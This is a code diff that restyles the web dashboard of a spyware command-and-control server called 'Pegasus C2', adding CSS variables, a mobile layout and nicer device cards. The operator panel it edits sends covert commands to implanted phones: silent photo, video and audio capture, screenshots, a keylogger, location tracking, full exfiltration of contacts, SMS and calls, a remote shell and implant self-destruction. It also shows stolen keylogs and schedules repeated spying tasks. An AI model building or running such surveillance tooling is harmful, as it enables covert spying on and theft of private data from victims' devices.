@@ -605,53 +605,101 @@ DASHBOARD_HTML = r'''
     <title>Pegasus C2 Dashboard</title>
     <meta name="viewport" content="width=device-width, initial-scale=1">
     <style>
+        :root {
+            --bg-main: #0f172a;
+            --bg-sidebar: #1e293b;
+            --bg-panel: #1e293b;
+            --bg-card: #334155;
+            --primary: #6366f1;
+            --primary-hover: #4f46e5;
+            --success: #10b981;
+            --danger: #ef4444;
+            --text-main: #f8fafc;
+            --text-dim: #94a3b8;
+            --border: #334155;
+            --sidebar-width: 280px;
+        }
+
         * { margin: 0; padding: 0; box-sizing: border-box; }
         body { 
-            font-family: 'Segoe UI', -apple-system, sans-serif;
-            background: #0a0e17;
-            color: #c8d6e5;
+            font-family: 'Inter', -apple-system, sans-serif;
+            background: var(--bg-main);
+            color: var(--text-main);
             display: flex; 
             height: 100vh;
+            overflow: hidden;
+        }
+
+        /* Mobile Header */
+        .mobile-header {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; right: 0;
+            height: 60px;
+            background: var(--bg-sidebar);
+            border-bottom: 1px solid var(--border);
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 20px;
+            z-index: 100;
+        }
+        .mobile-header h1 { font-size: 18px; color: var(--success); }
+        .mobile-header h1 span { color: var(--primary); }
+        #menuToggle {
+            background: none;
+            border: none;
+            color: var(--text-main);
+            font-size: 24px;
+            cursor: pointer;
         }
         
         /* Sidebar */
         .sidebar {
-            width: 280px;
-            background: #111827;
-            border-right: 1px solid #1f2937;
-            padding: 20px;
+            width: var(--sidebar-width);
+            background: var(--bg-sidebar);
+            border-right: 1px solid var(--border);
+            padding: 24px;
             display: flex;
             flex-direction: column;
+            flex-shrink: 0;
+            overflow-y: auto;
         }
         .sidebar h1 { 
-            font-size: 18px; color: #10b981; 
-            margin-bottom: 24px;
-            display: flex; align-items: center; gap: 8px;
+            font-size: 20px; color: var(--success);
+            margin-bottom: 32px;
+            display: flex; align-items: center; gap: 10px;
         }
-        .sidebar h1 span { color: #6366f1; }
+        .sidebar h1 span { color: var(--primary); }
         
-        .device-card {
-            background: #1a2035;
-            border: 1px solid #2a3045;
-            border-radius: 8px;
-            padding: 12px;
-            margin-bottom: 10px;
-            cursor: pointer;
-            transition: all 0.2s;
+        .sidebar-actions {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin-bottom: 24px;
         }
-        .device-card:hover { border-color: #6366f1; background: #1f2840; }
-        .device-card.active { border-color: #10b981; }
-        .device-card .name { font-weight: 600; font-size: 14px; }
-        .device-card .model { font-size: 12px; color: #8899aa; margin-top: 2px; }
+
+        .device-card {
+            background: var(--bg-panel);
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            padding: 16px;
+            margin-bottom: 12px;
+            cursor: pointer;
+            transition: all 0.2s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+        .device-card:hover { border-color: var(--primary); background: #2d3748; transform: translateY(-2px); }
+        .device-card.active { border-color: var(--success); background: #2d3748; box-shadow: 0 0 15px rgba(16, 185, 129, 0.1); }
+        .device-card .name { font-weight: 600; font-size: 15px; display: block; margin-bottom: 4px; }
+        .device-card .model { font-size: 13px; color: var(--text-dim); }
         .device-card .status {
             display: inline-block;
-            width: 8px; height: 8px;
+            width: 10px; height: 10px;
             border-radius: 50%;
-            margin-right: 6px;
+            margin-right: 8px;
         }
-        .device-card .status.online { background: #10b981; }
-        .device-card .status.offline { background: #ef4444; }
-        .device-card .meta { font-size: 11px; color: #6b7280; margin-top: 4px; }
+        .device-card .status.online { background: var(--success); box-shadow: 0 0 8px var(--success); }
+        .device-card .status.offline { background: var(--danger); }
+        .device-card .meta { font-size: 12px; color: var(--text-dim); margin-top: 8px; border-top: 1px solid var(--border); padding-top: 8px; }
         
         /* Main content */
         .main {
@@ -662,109 +710,158 @@ DASHBOARD_HTML = r'''
         }
         
         .top-bar {
-            padding: 16px 24px;
-            background: #111827;
-            border-bottom: 1px solid #1f2937;
+            padding: 20px 32px;
+            background: var(--bg-sidebar);
+            border-bottom: 1px solid var(--border);
             display: flex;
             justify-content: space-between;
             align-items: center;
         }
-        .top-bar h2 { font-size: 16px; }
-        .top-bar .stats { display: flex; gap: 20px; font-size: 13px; color: #8899aa; }
-        .top-bar .stats strong { color: #10b981; }
+        .top-bar h2 { font-size: 18px; font-weight: 600; }
+        .top-bar .stats { display: flex; gap: 24px; font-size: 14px; color: var(--text-dim); }
+        .top-bar .stats strong { color: var(--success); }
         
         .content {
             flex: 1;
-            padding: 20px 24px;
+            padding: 24px 32px;
             overflow-y: auto;
             display: grid;
-            grid-template-columns: 1fr 1fr;
-            gap: 16px;
+            grid-template-columns: repeat(auto-fit, minmax(400px, 1fr));
+            gap: 20px;
         }
         
         .panel {
-            background: #111827;
-            border: 1px solid #1f2937;
-            border-radius: 8px;
-            padding: 16px;
+            background: var(--bg-panel);
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            padding: 20px;
+            display: flex;
+            flex-direction: column;
         }
-        .panel h3 { font-size: 13px; color: #8899aa; margin-bottom: 12px; text-transform: uppercase; letter-spacing: 1px; }
+        .panel h3 { font-size: 14px; color: var(--text-dim); margin-bottom: 16px; text-transform: uppercase; letter-spacing: 1.5px; font-weight: 700; }
         
         .full-width { grid-column: 1 / -1; }
         
         .command-list {
             list-style: none;
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
         }
         .command-list li {
-            padding: 8px 0;
-            border-bottom: 1px solid #1f2937;
+            padding: 12px;
+            background: #2d3748;
+            border: 1px solid var(--border);
+            border-radius: 8px;
             font-size: 13px;
             cursor: pointer;
-            transition: color 0.2s;
+            transition: all 0.2s;
         }
-        .command-list li:hover { color: #6366f1; }
-        .command-list li .desc { color: #6b7280; font-size: 11px; }
+        .command-list li:hover { border-color: var(--primary); color: var(--primary); background: #334155; }
+        .command-list li .desc { display: block; color: var(--text-dim); font-size: 11px; margin-top: 4px; }
         
         .data-item {
-            padding: 8px;
-            margin-bottom: 6px;
-            background: #1a2035;
-            border-radius: 4px;
-            font-size: 12px;
+            padding: 12px;
+            margin-bottom: 10px;
+            background: #2d3748;
+            border-radius: 8px;
+            border-left: 3px solid var(--primary);
+            font-size: 13px;
             word-break: break-all;
         }
-        .data-item .timestamp { color: #6b7280; font-size: 10px; }
-        .data-item .preview { color: #d1d5db; margin-top: 4px; max-height: 60px; overflow: hidden; }
+        .data-item .timestamp { color: var(--text-dim); font-size: 11px; display: block; margin-bottom: 4px; }
+        .data-item .preview { color: var(--text-main); margin-top: 6px; font-family: 'JetBrains Mono', monospace; }
         
         button {
-            background: #6366f1;
+            background: var(--primary);
             color: white;
             border: none;
-            padding: 6px 12px;
-            border-radius: 4px;
-            font-size: 12px;
+            padding: 10px 16px;
+            border-radius: 8px;
+            font-size: 13px;
+            font-weight: 600;
             cursor: pointer;
+            transition: background 0.2s;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
         }
-        button:hover { background: #4f46e5; }
-        button.danger { background: #ef4444; }
+        button:hover { background: var(--primary-hover); }
+        button.danger { background: var(--danger); }
         button.danger:hover { background: #dc2626; }
         
+        input, select {
+            background: #2d3748;
+            color: var(--text-main);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            padding: 8px 12px;
+            font-size: 13px;
+            outline: none;
+        }
+        input:focus, select:focus { border-color: var(--primary); }
+
         .modal-overlay {
             display: none;
             position: fixed;
             inset: 0;
-            background: rgba(0,0,0,0.7);
-            z-index: 100;
+            background: rgba(0,0,0,0.8);
+            backdrop-filter: blur(4px);
+            z-index: 200;
             align-items: center;
             justify-content: center;
+            padding: 20px;
         }
         .modal-overlay.show { display: flex; }
         .modal {
-            background: #111827;
-            border: 1px solid #1f2937;
-            border-radius: 12px;
-            padding: 24px;
-            max-width: 90vw;
+            background: var(--bg-sidebar);
+            border: 1px solid var(--border);
+            border-radius: 16px;
+            padding: 32px;
+            width: 100%;
+            max-width: 600px;
             max-height: 90vh;
-            overflow: auto;
+            overflow-y: auto;
+            box-shadow: 0 20px 25px -5px rgba(0, 0, 0, 0.1);
         }
-        .modal h3 { margin-bottom: 16px; }
+        .modal h3 { margin-bottom: 20px; font-size: 20px; }
         
+        /* Mobile adjustments */
         @media (max-width: 768px) {
-            .sidebar { width: 200px; }
-            .content { grid-template-columns: 1fr; }
+            body { flex-direction: column; }
+            .mobile-header { display: flex; }
+            .sidebar {
+                position: fixed;
+                left: calc(-1 * var(--sidebar-width));
+                top: 60px;
+                bottom: 0;
+                z-index: 90;
+                transition: left 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+                box-shadow: 10px 0 15px rgba(0,0,0,0.5);
+            }
+            .sidebar.open { left: 0; }
+            .main { margin-top: 60px; }
+            .content { padding: 16px; grid-template-columns: 1fr; }
+            .top-bar { padding: 16px; flex-direction: column; align-items: flex-start; gap: 12px; }
+            .command-list { grid-template-columns: 1fr; }
         }
     </style>
 </head>
 <body>
 
-<div class="sidebar">
+<header class="mobile-header">
     <h1><span>◆</span> Pegasus C2</h1>
-    <div style="margin-bottom: 12px">
-        <button onclick="sendCommand('capture_photo')">📷 Capture Photo</button>
-        <button onclick="sendCommand('start_audio')">🎤 Record Audio</button>
+    <button id="menuToggle">☰</button>
+</header>
+
+<div class="sidebar" id="sidebar">
+    <h1><span>◆</span> Pegasus C2</h1>
+    <div class="sidebar-actions">
+        <button onclick="sendCommand('capture_photo')">📷 Photo</button>
+        <button onclick="sendCommand('start_audio')">🎤 Audio</button>
     </div>
-    <h3 style="font-size: 11px; color: #6b7280; text-transform: uppercase; margin-bottom: 8px;">Devices</h3>
+    <h3 style="font-size: 11px; color: var(--text-dim); text-transform: uppercase; margin-bottom: 12px; letter-spacing: 1px;">Connected Devices</h3>
     <div id="deviceList"></div>
 </div>
 
@@ -782,58 +879,58 @@ DASHBOARD_HTML = r'''
         <div class="panel">
             <h3>📋 Commands</h3>
             <ul class="command-list">
-                <li onclick="sendCommand('capture_photo')">capture_photo <span class="desc">— Silent photo capture</span></li>
-                <li onclick="sendCommand('start_video', {duration: 30})">start_video <span class="desc">— Record video (30s)</span></li>
-                <li onclick="sendCommand('start_audio')">start_audio <span class="desc">— Microphone capture</span></li>
-                <li onclick="sendCommand('screenshot')">screenshot <span class="desc">— Screen capture</span></li>
-                <li onclick="sendCommand('keylog_start')">keylog_start <span class="desc">— Enable keylogger</span></li>
-                <li onclick="sendCommand('keylog_stop')">keylog_stop <span class="desc">— Disable keylogger</span></li>
-                <li onclick="sendCommand('get_location')">get_location <span class="desc">— Force location update</span></li>
-                <li onclick="sendCommand('dump_data')">dump_data <span class="desc">— Exfiltrate all contacts, SMS, calls</span></li>
-                <li onclick="sendCommand('list_files')">list_files <span class="desc">— List files on device</span></li>
-                <li onclick="showShellModal()">shell <span class="desc">— Execute shell command</span></li>
-                <li onclick="sendCommand('delete_self')" style="color:#ef4444">delete_self <span class="desc">— Self-destruct implant</span></li>
+                <li onclick="sendCommand('capture_photo')">capture_photo <span class="desc">Silent photo capture</span></li>
+                <li onclick="sendCommand('start_video', {duration: 30})">start_video <span class="desc">Record video (30s)</span></li>
+                <li onclick="sendCommand('start_audio')">start_audio <span class="desc">Microphone capture</span></li>
+                <li onclick="sendCommand('screenshot')">screenshot <span class="desc">Screen capture</span></li>
+                <li onclick="sendCommand('keylog_start')">keylog_start <span class="desc">Enable keylogger</span></li>
+                <li onclick="sendCommand('keylog_stop')">keylog_stop <span class="desc">Disable keylogger</span></li>
+                <li onclick="sendCommand('get_location')">get_location <span class="desc">Force location update</span></li>
+                <li onclick="sendCommand('dump_data')">dump_data <span class="desc">Full data exfiltration</span></li>
+                <li onclick="sendCommand('list_files')">list_files <span class="desc">List device files</span></li>
+                <li onclick="showShellModal()">shell <span class="desc">Execute shell command</span></li>
+                <li onclick="sendCommand('delete_self')" style="color:var(--danger)">delete_self <span class="desc">Self-destruct implant</span></li>
             </ul>
         </div>
         
         <!-- Map placeholder -->
         <div class="panel">
             <h3>📍 Location</h3>
-            <div id="locationData">No location data received yet</div>
+            <div id="locationData" style="font-size: 13px; color: var(--text-dim);">No location data received yet</div>
         </div>
         
         <!-- Data Feed -->
         <div class="panel full-width">
             <h3>📡 Live Data Feed</h3>
-            <div id="dataFeed" style="max-height: 300px; overflow-y: auto;"></div>
+            <div id="dataFeed" style="max-height: 400px; overflow-y: auto;"></div>
         </div>
         
         <!-- Keylogs -->
         <div class="panel full-width">
             <h3>⌨️ Keylog Data</h3>
-            <div id="keylogData" style="max-height: 200px; overflow-y: auto; font-family: monospace; font-size: 11px;"></div>
+            <div id="keylogData" style="max-height: 250px; overflow-y: auto; font-family: 'JetBrains Mono', monospace; font-size: 12px; background: #0a0e17; padding: 12px; border-radius: 8px;"></div>
         </div>
 
         <!-- Task Scheduler -->
         <div class="panel">
             <h3>⏰ Task Scheduler</h3>
-            <div style="display:flex; gap:8px; margin-bottom:12px;">
-                <select id="taskCmd" style="background:#1a2035; color:white; border:1px solid #2a3045; border-radius:4px; padding:4px;">
+            <div style="display:flex; flex-wrap: wrap; gap:10px; margin-bottom:16px;">
+                <select id="taskCmd">
                     <option value="get_location">get_location</option>
                     <option value="screenshot">screenshot</option>
                     <option value="capture_photo">capture_photo</option>
                     <option value="keylog_start">keylog_start</option>
                 </select>
-                <input type="number" id="taskInterval" placeholder="sec" style="width:60px; background:#1a2035; color:white; border:1px solid #2a3045; border-radius:4px; padding:4px;">
+                <input type="number" id="taskInterval" placeholder="sec" style="width:80px;">
                 <button onclick="addScheduledTask()">Add Task</button>
             </div>
-            <div id="taskList" style="font-size:12px;"></div>
+            <div id="taskList" style="font-size:13px; display: flex; flex-direction: column; gap: 8px;"></div>
         </div>
 
         <!-- Command History -->
         <div class="panel">
             <h3>📜 Command History</h3>
-            <div id="commandHistory" style="max-height: 200px; overflow-y: auto; font-size: 11px;"></div>
+            <div id="commandHistory" style="max-height: 250px; overflow-y: auto; font-size: 12px;"></div>
         </div>
     </div>
 </div>
@@ -842,10 +939,12 @@ DASHBOARD_HTML = r'''
 <div class="modal-overlay" id="shellModal">
     <div class="modal">
         <h3>Execute Shell Command</h3>
-        <input type="text" id="shellCmd" placeholder="command" style="width:100%;padding:8px;background:#1a2035;border:1px solid #2a3045;color:white;border-radius:4px;margin-bottom:8px;">
-        <button onclick="sendShell()">Execute</button>
-        <button onclick="document.getElementById('shellModal').classList.remove('show')">Cancel</button>
-        <pre id="shellOutput" style="margin-top:12px;background:#0a0e17;padding:12px;border-radius:4px;max-height:300px;overflow:auto;font-size:11px;"></pre>
+        <input type="text" id="shellCmd" placeholder="e.g. ls -la /sdcard" style="width:100%; margin-bottom:16px;">
+        <div style="display: flex; gap: 10px; justify-content: flex-end;">
+            <button onclick="sendShell()">Execute</button>
+            <button class="danger" onclick="document.getElementById('shellModal').classList.remove('show')">Cancel</button>
+        </div>
+        <pre id="shellOutput" style="margin-top:20px; background:#0a0e17; padding:16px; border-radius:8px; max-height:300px; overflow:auto; font-size:12px; font-family: 'JetBrains Mono', monospace; color: var(--success);"></pre>
     </div>
 </div>
 
@@ -863,6 +962,11 @@ let dataStore = {
     files: [],
     sms: [],
     contacts: []
+};
+
+// Sidebar Toggle Logic
+document.getElementById('menuToggle').onclick = () => {
+    document.getElementById('sidebar').classList.toggle('open');
 };
 
 ws.onmessage = (event) => {
@@ -895,14 +999,19 @@ function renderDevices() {
         const card = document.createElement('div');
         card.className = 'device-card' + (selectedDevice === id ? ' active' : '');
         card.innerHTML = `
-            <div>
-                <span class="status ${dev.online ? 'online' : 'offline'}"></span>
+            <div style="display: flex; justify-content: space-between; align-items: center;">
                 <span class="name">${id.substring(0, 12)}...</span>
+                <span class="status ${dev.online ? 'online' : 'offline'}"></span>
             </div>
-            <div class="model">${dev.model || 'Unknown'}</div>
-            <div class="meta">${dev.privilege} · SDK ${dev.sdk} · ${dev.data_count || 0} records</div>
+            <div class="model">${dev.model || 'Unknown Device'}</div>
+            <div class="meta">
+                <span>${dev.privilege}</span> • <span>SDK ${dev.sdk}</span> • <span>${dev.data_count || 0} items</span>
+            </div>
         `;
-        card.onclick = () => selectDevice(id);
+        card.onclick = () => {
+            selectDevice(id);
+            if (window.innerWidth <= 768) document.getElementById('sidebar').classList.remove('open');
+        };
         container.appendChild(card);
     }
     
@@ -926,10 +1035,14 @@ async function refreshHistory() {
     const history = await res.json();
     const container = document.getElementById('commandHistory');
     container.innerHTML = history.map(h => `
-        <div style="border-bottom:1px solid #1f2937; padding:4px 0;">
-            <span style="color:#8899aa;">${h[4]}</span> | <strong>${h[2]}</strong> | <span style="color:${h[3]==='queued'?'#6366f1':'#10b981'}">${h[3]}</span>
+        <div style="border-bottom:1px solid var(--border); padding:8px 0; display: flex; justify-content: space-between;">
+            <div>
+                <strong style="color: var(--primary)">${h[2]}</strong>
+                <div style="color: var(--text-dim); font-size: 10px;">${new Date(h[4]).toLocaleString()}</div>
+            </div>
+            <span style="color:${h[3]==='queued'?'var(--primary)':'var(--success)'}; font-weight: bold;">${h[3].toUpperCase()}</span>
         </div>
-    `).join('');
+    `).join('') || '<div style="color: var(--text-dim)">No history...</div>';
 }
 
 async function refreshTasks() {
@@ -938,10 +1051,14 @@ async function refreshTasks() {
     const tasks = await res.json();
     const container = document.getElementById('taskList');
     container.innerHTML = tasks.filter(t => t[1] === selectedDevice).map(t => `
-        <div style="margin-bottom:4px; padding:4px; background:#1a2035; border-radius:4px;">
-            <strong>${t[2]}</strong> every ${t[3]}s | <span style="color:#6b7280;">Last: ${t[4] || 'Never'}</span>
+        <div style="padding:12px; background:#2d3748; border-radius:8px; border-left: 3px solid var(--success);">
+            <div style="display: flex; justify-content: space-between;">
+                <strong>${t[2]}</strong>
+                <span>Every ${t[3]}s</span>
+            </div>
+            <div style="color: var(--text-dim); font-size: 11px; margin-top: 4px;">Last Run: ${t[4] ? new Date(t[4]).toLocaleString() : 'Never'}</div>
         </div>
-    `).join('') || 'No tasks scheduled';
+    `).join('') || '<div style="color: var(--text-dim)">No tasks scheduled</div>';
 }
 
 async function addScheduledTask() {
@@ -970,14 +1087,14 @@ function showShellModal() {
 
 function sendShell() {
     const cmd = document.getElementById('shellCmd').value;
+    if (!cmd) return;
     sendCommand('shell', {command: cmd});
-    document.getElementById('shellOutput').textContent = 'Waiting for output...';
+    document.getElementById('shellOutput').textContent = '> Executing...';
 }
 
 function updateDataFeed() {
     const feed = document.getElementById('dataFeed');
     let html = '';
-    // Combine latest data from all types
     const allData = [];
     for (const [type, items] of Object.entries(dataStore)) {
         items.forEach(item => allData.push(item));
@@ -986,24 +1103,27 @@ function updateDataFeed() {
     
     allData.slice(0, 50).forEach(item => {
         html += `<div class="data-item">
-            <span class="timestamp">${item.timestamp}</span>
-            <strong>${item.data_type}</strong> 
-            <span class="preview">${item.preview || '(binary data)'}</span>
+            <span class="timestamp">${new Date(item.timestamp).toLocaleString()}</span>
+            <strong style="color: var(--primary)">${item.data_type.toUpperCase()}</strong>
+            <div class="preview">${escapeHtml(item.preview || '(Binary Data)')}</div>
         </div>`;
     });
-    feed.innerHTML = html || '<div class="data-item">Awaiting data...</div>';
+    feed.innerHTML = html || '<div style="color: var(--text-dim)">Awaiting incoming data stream...</div>';
 }
 
 function updateKeylogs() {
     const container = document.getElementById('keylogData');
     if (!dataStore.keylogs || dataStore.keylogs.length === 0) {
-        container.textContent = 'No keylog data...';
+        container.textContent = 'No keylog data captured...';
         return;
     }
-    const latest = dataStore.keylogs.slice(-10);
+    const latest = dataStore.keylogs.slice(-20);
     container.innerHTML = latest.map(k => 
-        `<div style="margin-bottom: 4px; color: #10b981;">${escapeHtml(k.data || k.preview || '')}</div>`
+        `<div style="margin-bottom: 6px; border-bottom: 1px solid #1e293b; padding-bottom: 4px;">
+            <span style="color: var(--success); opacity: 0.7;">></span> ${escapeHtml(k.data || k.preview || '')}
+        </div>`
     ).join('');
+    container.scrollTop = container.scrollHeight;
 }
 
 function escapeHtml(text) {
